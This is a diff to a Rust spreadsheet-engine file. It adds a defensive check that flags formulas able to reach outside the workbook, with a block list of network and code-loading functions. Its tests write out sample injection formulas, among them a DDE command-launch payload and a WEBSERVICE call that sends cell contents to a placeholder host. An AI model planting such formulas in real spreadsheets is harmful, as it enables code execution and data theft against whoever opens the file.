@@ -136,6 +136,59 @@ fn parse_ref(word: &str) -> Option<Reference> {
     })
 }
 
+/// Why a formula could reach outside the workbook once the file is opened
+/// in Excel or LibreOffice, which would run it: `None` for one that cannot.
+/// Our engine runs none of these, but the saved file would. Looked for
+/// anywhere in the formula, string literals included, so the check errs on
+/// the side of refusing.
+pub fn reaches_outside(formula: &str) -> Option<&'static str> {
+    // Newer functions are stored with a prefix (`_xlfn.WEBSERVICE`).
+    let upper = formula
+        .to_uppercase()
+        .replace("_XLFN.", "")
+        .replace("_XLWS.", "");
+    const FUNCTIONS: &[(&str, &str)] = &[
+        ("WEBSERVICE(", "WEBSERVICE fetches a web address"),
+        ("FILTERXML(", "FILTERXML works on fetched data"),
+        ("HYPERLINK(", "HYPERLINK opens an address when clicked"),
+        ("RTD(", "RTD talks to another program"),
+        ("CALL(", "CALL runs code from a library"),
+        ("REGISTER.ID(", "REGISTER.ID loads code from a library"),
+        ("IMPORTXML(", "IMPORTXML fetches a web address"),
+        ("IMPORTDATA(", "IMPORTDATA fetches a web address"),
+        ("IMPORTHTML(", "IMPORTHTML fetches a web address"),
+        ("IMPORTFEED(", "IMPORTFEED fetches a web address"),
+        ("IMPORTRANGE(", "IMPORTRANGE reads another spreadsheet"),
+        ("IMAGE(", "IMAGE fetches a picture from an address"),
+    ];
+    for (name, why) in FUNCTIONS {
+        // A name, not the end of a longer one (`MYCALL(`).
+        let mut from = 0;
+        while let Some(at) = upper[from..].find(name).map(|at| at + from) {
+            let before = upper[..at].chars().next_back();
+            if !before.is_some_and(|c| c.is_alphanumeric() || c == '_' || c == '.') {
+                return Some(why);
+            }
+            from = at + name.len();
+        }
+    }
+    if formula.contains('|') {
+        return Some("a | is how DDE links to another program are written");
+    }
+    if formula.contains('[') || formula.contains(']') {
+        return Some("[…] is how other workbooks are referred to");
+    }
+    if formula.contains("\\\\") || formula.contains("//") {
+        return Some("it names a network share or a web address");
+    }
+    for scheme in ["HTTP:", "HTTPS:", "FILE:", "FTP:", "SMB:", "MAILTO:"] {
+        if upper.contains(scheme) {
+            return Some("it names an address outside the workbook");
+        }
+    }
+    None
+}
+
 #[cfg(test)]
 mod tests {
     use super::shift;
@@ -174,5 +227,31 @@ mod tests {
     fn references_moved_off_the_sheet_become_ref_errors() {
         assert_eq!(shift("A1", -1, 0), "#REF!");
         assert_eq!(shift("XFD1", 0, 1), "#REF!");
+    }
+
+    #[test]
+    fn formulas_that_reach_outside_are_found() {
+        for formula in [
+            "WEBSERVICE(\"https://x.example/?\"&A1)",
+            "filterxml(B1,\"//a\")",
+            "HYPERLINK(\"https://x.example\",\"go\")",
+            "SUM([Other.xlsx]Sheet1!A1:A3)",
+            "'\\\\host\\share\\[b.xlsx]S'!A1",
+            "cmd|' /C calc'!A0",
+            "\"http://x.example\"",
+            "IMPORTXML(\"u\",\"x\")",
+            "_xlfn.WEBSERVICE(A1)",
+        ] {
+            assert!(super::reaches_outside(formula).is_some(), "{formula}");
+        }
+        for formula in [
+            "SUM(A1:A3)",
+            "B2*C2+B3*C3",
+            "MYCALL(1)",
+            "IF(A1>0,\"yes\",\"no\")",
+            "TEXT(A1,\"0.00\")",
+        ] {
+            assert_eq!(super::reaches_outside(formula), None, "{formula}");
+        }
     }
 }
